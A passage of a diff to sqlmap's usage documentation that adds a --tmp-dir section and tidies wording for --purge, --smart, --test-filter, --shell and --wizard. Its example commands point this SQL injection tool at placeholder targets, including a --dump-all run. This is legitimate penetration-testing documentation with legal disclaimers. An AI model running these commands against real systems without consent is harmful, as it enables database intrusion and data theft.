-In case that user decides to safely remove all content from sqlmap's data directory (e.g. `$HOME/.local/share/sqlmap`), containing all target details from previous sqlmap runs, he can use switch `--purge`. While purging, all files from (sub)directories in data folder will be overwritten with random data, truncated, renamed to random names, (sub)directories will be renamed to random names too, and finally the whole directory tree will be deleted.
+In case the user decides to safely remove all content from sqlmap's data directory (e.g. `$HOME/.local/share/sqlmap`), containing all target details from previous sqlmap runs, they can use switch `--purge`. While purging, all files from (sub)directories in data folder will be overwritten with random data, truncated, renamed to random names, (sub)directories will be renamed to random names too, and finally the whole directory tree will be deleted.
 
 Example run:
 
@@ -2731,11 +3612,23 @@ $ python sqlmap.py --purge -v 3
 [...]
 ```
 
+### Local directory for storing temporary files
+
+Option: `--tmp-dir`
+
+During the run sqlmap stores some data into temporary files, like large dumped tables (swapped to the disk instead of kept in memory), hashes stored for further processing with other tools, crawling results and cookie jars. These are kept in a per-run subdirectory (named `sqlmap` followed by a random string and the process ID) inside the system's temporary directory (e.g. `/tmp`), which is removed at the end of the run unless there is something worth keeping in it.
+
+In case that location is not suitable (e.g. it is small or memory-backed and you are about to dump a big table, or it is not writable), you can provide a different one with this option. sqlmap will create the directory if it doesn't exist, check that it is writable, and create its per-run subdirectory inside of it. For example:
+
+```
+$ python sqlmap.py -u "http://www.target.com/vuln.php?id=1" --dump-all --tmp-dir=/mnt/storage/tmp
+```
+
 ### Conduct thorough tests only if positive heuristic(s)
 
-Switch `--smart`
+Switch: `--smart`
 
-There are cases when user has a large list of potential target URLs (e.g. provided with option `-m`) and he wants to find a vulnerable target as fast as possible. If switch `--smart` is used, only parameters with which DBMS error(s) can be provoked, are being used further in scans. Otherwise they are skipped.
+There are cases when the user has a large list of potential target URLs (e.g. provided with option `-m`) and they want to find a vulnerable target as fast as possible. If switch `--smart` is used, only parameters with which DBMS error(s) can be provoked, are being used further in scans. Otherwise they are skipped.
 
 Example against a MySQL target:
 
@@ -2791,7 +3684,7 @@ mns' injectable
 
 ### Select (or skip) tests by payloads and/or titles
 
-Option `--test-filter`
+Option: `--test-filter`
 
 In case that you want to filter tests by their payloads and/or titles you can use this option. For example, if you want to test all payloads which have `ROW` keyword inside, you can use `--test-filter=ROW`.
 
@@ -2829,7 +3722,7 @@ x)
 [...]
 ```
 
-Option `--test-skip=TEST`
+Option: `--test-skip=TEST`
 
 In case that you want to skip tests by their payloads and/or titles you can use this option. For example, if you want to skip all payloads which have `BENCHMARK` keyword inside, you can use `--test-skip=BENCHMARK`.
 
@@ -2837,7 +3730,7 @@ In case that you want to skip tests by their payloads and/or titles you can use 
 
 Switch: `--shell`
 
-By using switch `--shell` user will be presented with the interactive sqlmap shell which has the history of all previous runs with used options and/or switches:
+By using switch `--shell` the user will be presented with the interactive sqlmap shell which has the history of all previous runs with used options and/or switches:
 
 ```
 $ python sqlmap.py --shell
@@ -2847,7 +3740,7 @@ sqlmap > -u "https://sekumart.sekuripy.hr/product.php?id=1" --technique=BEU \
  ___ ___| |_____ ___ ___  {1.0-dev-2188502}
 |_ -| . | |     | .'| . |
 |___|_  |_|_|_|_|__,|  _|
-      |_|           |_|   http://sqlmap.org
+      |_|           |_|   https://sqlmap.org
 
 [!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual
  consent is illegal. It is the end user's responsibility to obey all applicable
@@ -2918,7 +3811,7 @@ sqlmap-shell> -u "https://sekumart.sekuripy.hr/product.php?id=1" --banner
  ___ ___| |_____ ___ ___  {1.0-dev-2188502}
 |_ -| . | |     | .'| . |
 |___|_  |_|_|_|_|__,|  _|
-      |_|           |_|   http://sqlmap.org
+      |_|           |_|   https://sqlmap.org
 
 [!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual
  consent is illegal. It is the end user's responsibility to obey all applicable
@@ -2964,7 +3857,7 @@ sqlmap-shell> exit
 
 Switch: `--wizard`
 
-For beginner users there is a wizard interface which uses a simple workflow with as little questions as possible. If user just enters target URL and uses default answers (e.g. by pressing `Enter`) he should have a properly set sqlmap run environment by the end of the workflow.
+For beginner users there is a wizard interface which uses a simple workflow with as few questions as possible. If the user just enters target URL and uses default answers (e.g. by pressing `Enter`) they should have a properly set sqlmap run environment by the end of the workflow.
 
 Example against a Microsoft SQL Server target:
 
@@ -2972,7 +3865,7 @@ Example against a Microsoft SQL Server target:
 $ python sqlmap.py --wizard
 
     sqlmap/1.0-dev-2defc30 - automatic SQL injection and database takeover tool
-    http://sqlmap.org
+    https://sqlmap.org
 
 [!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual
  consent is illegal. It is the end user's responsibility to obey all applicable 
